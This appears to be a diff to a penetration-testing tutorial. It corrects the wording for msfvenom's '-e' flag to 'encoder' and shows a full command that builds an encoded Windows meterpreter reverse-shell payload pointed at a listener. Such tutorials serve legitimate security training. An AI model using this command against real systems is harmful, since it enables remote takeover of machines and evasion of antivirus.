@@ -54,6 +54,6 @@ Now that our payload has been created and our listener is active, we need to del
 
 ### Another Windows example
 
-This time we'll use msfvenom to generate our Windows payload using the same host/port as in our previous example. The "-f" flag allows us to specify the format (exe), the "-e" flag lets us specify the specific exploit, and the "-o" flag lets us specify the output to generate (a file called payload.exe
+This time we'll use msfvenom to generate our Windows payload using the same host/port as in our previous example. The "-f" flag allows us to specify the format (exe), the "-e" flag lets us specify the specific encoder, and the "-o" flag lets us specify the output to generate (a file called payload.exe)
 
 `msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.1.1.10 LPORT=4444 -f exe -e x86/shikata_ga_nai -o payload.exe`
